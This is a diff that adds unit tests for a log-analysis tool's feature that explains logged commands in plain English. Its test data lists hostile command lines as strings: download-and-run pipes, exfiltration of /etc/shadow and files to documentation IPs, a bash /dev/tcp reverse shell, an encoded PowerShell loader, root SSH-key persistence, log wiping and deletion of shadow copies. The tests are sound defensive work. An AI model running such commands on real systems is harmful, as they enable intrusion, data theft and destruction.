@@ -4102,3 +4102,42 @@ test('login row opens exactly its successful records, including unnamed accounts
   assert.deepEqual(events.filter(compile('user:=Admin')).map(e => e.n), [1, 2, 3, 9], 'existing case-insensitive exact filters are unchanged');
   assert.deepEqual(events.filter(compile('user:==Admin -type:=="Successful login"')).map(e => e.n), [2]);
 });
+
+import { commandOf, explainCommand, explainCommands } from '../js/explain.js';
+
+test('commands are explained in plain English', () => {
+  for (const [command, says] of [
+    ['/usr/bin/curl -s http://198.51.100.200/x.sh -o /tmp/.x', 'Downloads x.sh from 198.51.100.200 and saves it as /tmp/.x.'],
+    ['curl -s http://198.51.100.23/u.sh | sh', 'Downloads u.sh from 198.51.100.23, then runs it.'],
+    ['curl -sT /tmp/.q.tgz https://transfer.example.net/u/q.tgz', 'Uploads /tmp/.q.tgz to transfer.example.net.'],
+    ['curl -d @/etc/shadow http://192.0.2.1/', 'Sends the file of scrambled passwords (/etc/shadow) to 192.0.2.1.'],
+    ['tar czf - /srv/hr | nc 192.0.2.1 99', 'Packs /srv/hr, then sends it to 192.0.2.1.'],
+    ['/usr/sbin/usermod -aG sudo sysupdate', 'Gives sysupdate admin rights.'],
+    ['usermod -aG docker ann', 'Puts ann in the docker group.'],
+    ['echo "ssh-ed25519 AAAA" >> /root/.ssh/authorized_keys', 'Adds "ssh-ed25519 AAAA" to the list of keys that can log in (/root/.ssh/authorized_keys).'],
+    ['> /var/log/auth.log', 'Empties the login log (/var/log/auth.log).'],
+    ['bash -i >& /dev/tcp/192.0.2.1/443 0>&1', 'Lets 192.0.2.1 control this computer.'],
+    ['chmod +x /tmp/a && /tmp/a', 'Lets /tmp/a run as a program, then runs /tmp/a.'],
+    ['vssadmin delete shadows /all /quiet', 'Deletes every restore point.'],
+    ['reg add HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Sync /d C:\\Users\\Public\\a.exe', 'Makes C:\\Users\\Public\\a.exe start at every sign-in.'],
+    ['"C:\\Windows\\System32\\cmd.exe" /c "whoami & ipconfig"', 'Shows which account this is, then shows this computer\'s network addresses.'],
+    [`powershell -w hidden -enc ${utf16("IEX (New-Object Net.WebClient).DownloadString('http://192.0.2.1/a.ps1')")}`, 'Downloads a script from 192.0.2.1 and runs it.']
+  ]) assert.equal(explainCommand(command), says, command);
+});
+
+test('a command with any part Signal does not know gets no explanation', () => {
+  for (const command of ['', undefined, 'EXCEL.EXE stock.xlsx', '/usr/local/bin/backup --check', 'cat /etc/passwd; frobnicate', 'rm -rf $(cat list)', 'cat `id`', 'curl http://192.0.2.1/a || rm -rf /srv',
+    'curl -X DELETE http://192.0.2.1/a', 'curl -K /tmp/c http://192.0.2.1/a', 'scp -o ProxyCommand=/tmp/x a b:c', 'whoami ipconfig', 'kill -HUP 12', 'echo "unfinished', 'toString', '__proto__ x',
+    "powershell IEX (New-Object Net.WebClient).DownloadString('http://192.0.2.1/a') Remove-Item C:\\x", `powershell -c "Set-MpPreference -DisableRealtimeMonitoring $true; evil"`, 'id;'.repeat(600)])
+    assert.equal(explainCommand(command), null, command);
+  assert.equal(explainCommand('whoami\nrm -rf /srv'), 'Shows which account this is, then deletes /srv.');
+});
+
+test('only recorded commands are explained, once each, with the rest counted', () => {
+  const { events } = parseLogs(['/usr/bin/id', '/usr/bin/id', '/opt/tool --go'].map(c => `2026-11-30T08:15:00Z web-01 sudo: ann : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=${c}`).join('\n'));
+  assert.deepEqual(explainCommands(events), { known: [{ command: '/usr/bin/id', says: 'Shows which account this is.' }], unknown: 1 });
+  const web = path => commandOf({ type: 'Web request', category: 'web', fields: { path } });
+  assert.equal(web('/uploads/a.php?cmd=cat+/etc/passwd'), 'cat /etc/passwd');
+  assert.equal(web('/search?q=id'), ''); assert.equal(web('/a.php?cmd=%E0%A4%A'), '');
+  assert.equal(commandOf({ type: 'Router command', category: 'config', fields: { command: 'reload' } }), ''); assert.equal(commandOf(undefined), '');
+});
